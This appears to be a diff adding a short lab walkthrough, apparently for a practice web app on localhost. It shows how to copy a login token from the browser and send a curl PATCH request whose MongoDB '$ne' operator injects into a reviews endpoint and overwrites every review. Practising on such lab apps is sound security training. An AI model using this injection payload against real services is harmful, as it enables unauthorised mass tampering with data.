@@ -1,0 +1,33 @@
+1️⃣ Log in and get the token
+Go to http://localhost:3000/#/login
+
+Log in as any existing user.
+
+Open DevTools → Network tab.
+
+Look at any request sent after login (e.g., /rest/user/whoami).
+
+In the Request Headers, copy the value of
+
+makefile
+Copy
+Edit
+Authorization: Bearer <your_token_here>
+2️⃣ Send the PATCH request
+You can use Postman, curl, or your browser's DevTools (XHR/fetch) to send the request.
+
+Example with curl:
+
+bash
+Copy
+Edit
+curl -X PATCH http://localhost:3000/rest/products/reviews \
+-H "Content-Type: application/json" \
+-H "Authorization: Bearer <your_token_here>" \
+-d '{ "id": { "$ne": -1 }, "message": "NoSQL Injection!" }'
+3️⃣ What’s happening here
+{ "id": { "$ne": -1 } } is NoSQL injection — $ne means “not equal to” in MongoDB, so it matches all reviews except the one with id = -1 (which probably doesn’t exist).
+
+This changes every matching review’s message to "NoSQL Injection!".
+
+This works because the API doesn’t sanitize Mongo query operators in user input.
